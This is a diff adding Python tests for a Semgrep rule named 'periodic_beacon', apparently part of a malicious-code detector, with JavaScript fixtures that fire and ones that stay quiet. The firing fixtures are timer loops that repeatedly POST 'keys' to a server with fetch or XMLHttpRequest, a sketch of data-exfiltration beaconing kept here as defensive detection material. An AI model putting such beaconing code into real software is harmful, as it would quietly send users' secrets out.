@@ -263,3 +263,28 @@ def test_array_of_two_random_looking_servers_fires(tmp_path):
 @requires_semgrep
 def test_one_such_url_or_two_in_separate_arrays_does_not_fire(tmp_path):
     assert SL not in _rule_ids(NOT_A_SERVER_LIST, tmp_path)
+
+
+PB = "periodic_beacon"
+
+TIMER_THAT_SENDS = """
+setInterval(() => { fetch(server, { method: "POST", body: keys }); }, 5000);
+setInterval(function () { var x = new XMLHttpRequest(); x.open("POST", u); x.send(keys); }, 3000);
+"""
+
+TIMER_ONLY = """
+setInterval(function () { tick(); }, 1000);
+setInterval(() => { clock.textContent = Date.now(); }, 1000);
+setInterval(refresh, 1000);
+fetch("https://api.example.com/once");
+"""
+
+
+@requires_semgrep
+def test_a_timer_that_makes_a_network_call_is_a_beacon(tmp_path):
+    assert PB in _rule_ids(TIMER_THAT_SENDS, tmp_path)
+
+
+@requires_semgrep
+def test_a_timer_without_a_network_call_is_not_a_beacon(tmp_path):
+    assert PB not in _rule_ids(TIMER_ONLY, tmp_path)
